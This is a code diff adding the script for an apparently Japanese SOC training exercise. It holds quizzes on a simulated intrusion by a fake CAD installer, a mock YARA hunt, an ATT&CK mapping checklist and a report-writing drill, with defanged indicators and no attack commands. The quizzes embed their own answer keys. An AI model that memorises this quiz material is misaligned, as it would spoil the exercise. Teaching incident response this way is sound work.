+        x.addEventListener("click", function(){ recipe.splice(i, 1); draw(); calc(); }); li.appendChild(x); list.appendChild(li);
+      });
+    }
+    function calc(){
+      var b = enc.encode(input.value), err = null;
+      for (var i = 0; i < recipe.length; i++){ try { b = OPS[recipe[i]].run(b); } catch(e){ err = (i + 1) + "番目の " + OPS[recipe[i]].label + ":" + e.message; break; } }
+      out.textContent = err ? "" : dec.decode(b).replace(/[\u0000-\u0008\u000b-\u001f\u007f]/g, "·");
+      if (err){ st.className = "chef-status is-err"; st.textContent = err; return; }
+      if (dec.decode(b) === GOAL){
+        st.className = "chef-status is-ok"; st.textContent = "読めるようになりました！";
+        if (!solved){ solved = true; $("misp").hidden = false; finish("chef"); }
+      } else { st.className = "chef-status"; st.textContent = recipe.length ? "まだ読めません。" : "材料のままです。"; }
+    }
+    input.addEventListener("input", calc); draw(); calc();
+  })();
+  quiz("q5", [
+    "一致なし。はじめて見るドメイン",
+    "一致あり。12月にマモル君が共有した事件のイベント(と、ほかの会社のイベント)に、同じドメインがある",
+    "一致あり。ただし、ふつうの画像配信サービスのドメインだった"
+  ], 1,
+    "img-cache-cdn[.]net は、12月の事件で鈴木さんのPCの winupd.exe が通信していた相手です(第7章)。第8章で共有したイベントと結びつき、同じ攻撃者がまた来たと分かりました。共有は、ほかの会社だけでなく、未来の自分たちも助けます。");
+
+  /* ---- STEP 5 ---- */
+  quiz("q6", [
+    "大きなデータが送り出されているので、すでに設計図が盗まれた",
+    "プログラムを受け取ったあと、10分おきに指示を待っている。いまのところ、大きな送信はない",
+    "通信は暗号化されているので、何も分からない"
+  ], 1,
+    "812,544 バイトは「受け取った」量で、cadsync.exe のダウンロードです。そのあとは10分おきに300バイトほどの問い合わせだけ。いまはまだ持ち出しの形跡はありませんが、指示が来ればいつでも始まります。だから、早く切り離します(第3章)。");
+
+  /* ---- STEP 6: hunt ---- */
+  $("huntGo").addEventListener("click", function(){
+    var btn = $("huntGo"), meta = $("huntMeta"), n = 0; btn.disabled = true; $("huntOut").textContent = "";
+    (function step(){
+      n = Math.min(200, n + 40); meta.textContent = "Generic.Detection.Yara.Glob を実行中…… " + n + " / 200 台が応答";
+      if (n < 200){ setTimeout(step, reduce ? 0 : 150); return; }
+      meta.textContent = "200台が応答し、1台で一致しました。";
+      $("huntOut").appendChild(table(["PC", "見つかったファイル", "結果"], [
+        ["MKS-SE-11", "C:\\ProgramData\\CadSync\\cadsync.exe", "一致:SyncSvc_Family"],
+        ["MKS-SE-07", "C:\\Users\\t.hara\\Downloads\\CADViewer_Free_Setup.exe", "一致なし(実行された記録もなし)"]
+      ]));
+      btn.disabled = false; $("q7Box").hidden = false; finish("hunt");
+    })();
+  });
+  quiz("q7", [
+    "今すぐネットワークから切り離す",
+    "インストーラーは実行されていないので、原さんに、ファイルを消してもらう",
+    "何もしなくてよい"
+  ], 1,
+    "MKS-SE-07 では、インストーラーをダウンロードしただけで、実行も、あやしいプログラムも見つかりませんでした。切り離すほどではありませんが、あとでうっかり実行しないよう、消してもらいます(第9章の木村さんのメールと同じ考え方)。cadsync.exe は、名前もドメインもちがうのに、第6章のYARAルールで見つかりました。");
+
+  /* ---- STEP 7: ATT&CK (don't copy December's map) ---- */
+  var TTP = [
+    {t: "T1566.001 フィッシング:添付ファイル", ok: false, why: "今回は、メールではありません。12月の地図を、そのまま写さないように。"},
+    {t: "T1204.002 利用者に悪いファイルを開かせる(偽のインストーラー)", ok: true},
+    {t: "T1059.001 PowerShellで命令する", ok: true},
+    {t: "T1027 命令を読みにくくする(-enc)", ok: true},
+    {t: "T1105 外から道具を持ちこむ(cadsync.bin のダウンロード)", ok: true},
+    {t: "T1547.001 Runキーに登録する", ok: true},
+    {t: "T1071.001 Webの通信で指示を受ける", ok: true},
+    {t: "T1041 C2の通信路で持ち出す", ok: false, why: "まだ、大きな送信は見つかっていません。確かめていないことは、地図にぬりません。"}
+  ];
+  function drill(boxId, btnId, resId, items, key, why, after){
+    var box = $(boxId), miss = 0, first = true;
+    items.forEach(function(s, i){
+      var lab = el("label"), inp = document.createElement("input"); inp.type = "checkbox"; inp.value = String(i);
+      lab.appendChild(inp); lab.appendChild(el("span", null, s.t)); box.appendChild(lab);
+    });
+    var boxes = Array.prototype.slice.call(box.querySelectorAll("input")), need = items.filter(function(s){ return s.ok; }).length;
+    function end(kind, head){
+      boxes.forEach(function(b){ var ok = items[+b.value].ok; b.checked = ok; b.disabled = true; b.parentNode.classList.add(ok ? "is-ok" : "is-off"); });
+      $(btnId).disabled = true; result($(resId), kind, head, why); finish(key); if (after) after();
+    }
+    $(btnId).addEventListener("click", function(){
+      var picked = boxes.filter(function(b){ return b.checked; }).map(function(b){ return +b.value; });
+      if (!picked.length){ result($(resId), "info", "まだ選ばれていません。 ", "当てはまるものに、すべてチェックを入れてね。"); return; }
+      var wrong = picked.filter(function(i){ return !items[i].ok; }), right = picked.length - wrong.length, ok = !wrong.length && right === need;
+      if (first){ first = false; scoreIt(key, ok); }
+      if (ok){ end("ok", "正解！ "); return; }
+      if (++miss >= 3){ end("ng", "答えを表示します。 "); return; }
+      result($(resId), "ng", "おしい！ ", (wrong.length ? items[wrong[0]].why + " " : "") + (right < need ? "当てはまるものが、あと " + (need - right) + " つあります。" : "") + "(あと " + (3 - miss) + " 回まちがえると、答えが出ます)");
+    });
+  }
+  drill("ttp", "ttpCheck", "ttpRes", TTP, "ttp",
+    "今回は「偽のインストーラー → 夜中にPowerShell → ダウンロード → 居すわり → 指示待ち」。12月とは入口がちがい、持ち出しはまだです。同じ攻撃者でも、毎回同じ手口とはかぎりません。");
+
+  /* ---- STEP 8: report ---- */
+  var REP = [
+    {t: "【発生】1月13日 2:46ごろから(きっかけは、1月12日 17:55 のダウンロード)", ok: true},
+    {t: "【対象】設計部のPC「MKS-SE-11」(利用者:小野さん)", ok: true},
+    {t: "【内容】無料のCADビューアーを装ったインストーラーが、夜中にPowerShellを動かしてプログラムを入れ、自動起動に登録。12月の事件と同じ攻撃者の通信先と、10分おきに通信している", ok: true},
+    {t: "【原因】小野さんが、勝手にソフトを入れたせいです。厳しく注意してください", ok: false, why: "個人を責める書き方は、次から報告が遅れる原因になります(第0章)。"},
+    {t: "【被害】設計図が盗まれました", ok: false, why: "大きな送信は見つかっていません。確かめていない推測です(第2章)。"},
+    {t: "【お願い】朝いちばんに MKS-SE-11 をネットワークから切り離してください(電源は切らないで)。MKS-SE-07 の「ダウンロード」の CADViewer_Free_Setup.exe を消してください", ok: true},
+    {t: "【参考】img-cache-cdn[.]net のIPアドレスは 198.51.100.66、HTTPのPOSTは /api/v2/sync、ハッシュは……(以下、技術情報が30行)", ok: false, why: "技術情報は案件に記録してあります。忙しい相手の時間をうばわないように(第0章)。"},
+    {t: "【次の連絡】9:00までに、調査の続きをご連絡します", ok: true}
+  ];
+  drill("rep", "repCheck", "repRes", REP, "rep",
+    "入れるのは「いつ・どれ・何が起きた・何をしてほしい・次はいつ」。推測、個人を責める言葉、長い技術情報は入れません。",
+    function(){
+      var body = "丸山課長\nカギマル・セキュリティ SOCのマモルです。夜分に失礼します。至急ご確認ください。\n\n";
+      REP.forEach(function(l){ if (l.ok) body += l.t + "\n"; });
+      $("mailBody").textContent = body; $("mail").hidden = false;
+    });
+})();
+</script>
+</body>
+</html>
